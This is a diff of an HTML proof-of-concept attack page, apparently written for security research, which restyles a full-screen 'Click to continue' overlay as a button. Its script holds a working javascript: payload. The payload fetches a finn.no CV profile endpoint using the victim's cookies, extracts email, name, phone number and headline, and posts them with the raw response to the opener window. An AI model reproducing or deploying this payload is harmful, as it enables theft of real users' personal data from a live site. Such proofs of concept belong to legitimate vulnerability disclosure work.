@@ -19,8 +19,8 @@
   details { margin-top:24px; }
   summary { cursor:pointer; color:var(--accent); font-size:14px; }
   pre { margin:12px 0 0; padding:14px; background:#f8f9fb; border:1px solid var(--line); border-radius:6px; max-height:420px; overflow:auto; font:12px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; white-space:pre-wrap; word-break:break-all; color:#111; }
-  .gate { display:none; position:fixed; inset:0; background:#fff; align-items:center; justify-content:center; cursor:pointer; z-index:10; }
-  .gate div { font-size:15px; color:var(--muted); }
+  .gate { display:none; position:fixed; inset:0; width:100%; height:100%; padding:0; border:0; background:#fff; align-items:center; justify-content:center; cursor:pointer; z-index:10; font:inherit; color:var(--muted); appearance:none; }
+  .gate .gate-text { font-size:15px; color:var(--muted); }
   [hidden] { display:none !important; }
 </style>
 </head>
@@ -50,7 +50,7 @@
   </section>
 </div>
 
-<div id="gate" class="gate"><div>Click to continue</div></div>
+<button id="gate" class="gate" type="button"><span class="gate-text">Click to continue</span></button>
 
 <script>
   window.POC_PAYLOAD = `javascript:(async()=>{var t=await (await fetch('https://www.finn.no/job/profile/your-cv.data',{credentials:'include',cache:'no-store'})).text();var q=String.fromCharCode(34);function g(k){var a=q+k+q+','+q;var i=t.indexOf(a);if(i<0)return null;i+=a.length;var o='';for(;i<t.length;i++){var c=t[i];if(c===String.fromCharCode(92)){o+=t[i+1];i++;}else if(c===q){break;}else{o+=c;}}return o;}var d={email:g('email'),firstName:g('firstName'),lastName:g('lastName'),phone:g('phoneNumber'),headline:g('headline'),csrfTokenLen:(g('csrfToken')||'').length,responseBytes:t.length};var w=window.opener||top.opener;if(w){w.postMessage({type:'PII',parsed:d,raw:t,url:'/job/profile/your-cv.data'},'*');}top.document.documentElement.setAttribute('data-finn-poc','pii');})();//`;
